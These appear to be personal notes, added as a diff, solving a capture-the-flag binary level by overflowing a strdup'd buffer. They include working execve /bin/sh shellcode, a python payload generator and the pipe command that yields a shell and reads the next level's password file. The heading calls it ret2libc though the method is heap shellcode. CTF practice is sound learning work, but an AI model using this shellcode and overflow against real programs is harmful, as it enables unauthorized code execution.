@@ -1,0 +1,33 @@
+Bypass the buffer overflow protection and trigger a ret2libc exploit
+ to run a shell and access the flag in /home/user/level3/.pass
+design:
+Put shellcode in the heap
+
+Overflow return address to point to the heap
+
+by placing a shellcode at the start of our input and overflowing 
+the return address with the heap address returned by strdup
+we safely redirect execution to an executable memory
+bypassing stack protections and gaining control.
+
+
+
+*get heap address:
+ltrace ./level2
+
+type some crap...
+*address returned by strdup(print in hex)
+printf "%x" 134520840
+
+*Shell code:
+"\x6a\x0b\x58\x99\x52\x68\x2f\x2f\x73\x68" +
+"\x68\x2f\x62\x69\x6e\x89\xe3\x31\xc9\xcd\x80"
+
+*PAYLOAD (add written in little endian)
+python -c 'print(b"SHELLCODE_HERE" + b"X" * (76 - len(b"SHELLCODE_HERE")) + b"DUMM" + b"REVERSED_STRDUP_ADDRESS_HERE")' > /tmp/payload
+python -c "print '\x6a\x0b\x58\x99\x52\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x31\xc9\xcd\x80' + 59 * 'X' + '\x08\x04\xa0\x08'[::-1]" > /tmp/2
+
+cat /tmp/2 - | ./level2 (what is this -)
+
+cat /home/user/level3/.pass
+
